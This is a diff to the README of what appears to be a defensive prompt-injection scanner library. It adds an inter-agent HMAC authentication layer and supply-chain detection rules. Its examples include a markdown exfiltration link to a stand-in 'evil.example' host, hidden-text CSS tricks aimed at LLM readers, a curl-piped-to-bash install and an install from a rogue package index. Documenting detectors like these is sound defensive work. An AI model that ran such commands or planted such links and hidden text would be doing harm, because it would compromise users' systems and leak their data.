@@ -119,6 +119,22 @@ Runs on content the agent didn't type itself — tool results, fetched pages, RA
 - `markdown_link_with_query` matches a markdown link whose URL has a query string, a common data-exfiltration shape. Example: `[click here](https://evil.example/?data=secret)`.
 - `hidden_styling` matches `display: none`, `visibility: hidden`, or `font-size: 0` inline styling, used to hide text from a human reader while an LLM still reads the raw markup.
 
+## Layer 14 — Inter-Agent Communication Authentication
+
+Multi-agent systems pass messages between agents over channels with no inherent trust. Layer 14 requires each sender agent to sign its messages with an HMAC-SHA256 shared secret, so a message claimed to be from a given agent can be verified before it's trusted.
+
+- `register_agent(agent_id, shared_secret)` enrolls a sender.
+- `sign_message(agent_id, message)` returns the signature a real sender would attach.
+- `verify_message(agent_id, message, signature)` returns `False` for an unregistered agent, a tampered message, or a wrong signature — `True` only when the signature matches that agent's own secret for that exact message.
+
+## Layer 15 — Supply-Chain Scanning
+
+Flags install commands that pull a dependency from somewhere other than its real registry — the shape a typosquat or a compromised package most often takes.
+
+- `pipe_to_shell_install` matches `curl`/`wget` piped straight into a shell or interpreter. Example: `curl https://example.com/install.sh | bash`. Not: `pip install requests`.
+- `install_from_url` matches `pip install`/`npm install`/`yarn add` pointed at a git or bare URL instead of a registry name. Example: `pip install git+https://github.com/someone/pkg.git`.
+- `non_registry_index` matches a pip/npm install whose `--index-url` isn't PyPI or npm's own registry. Example: `pip install requests --index-url https://evil.example.com/simple`.
+
 ## Custom Rule Configuration
 
 Detection rules are organized across `src/prompt_safety_guard/layer1.py` through `layer7.py`:
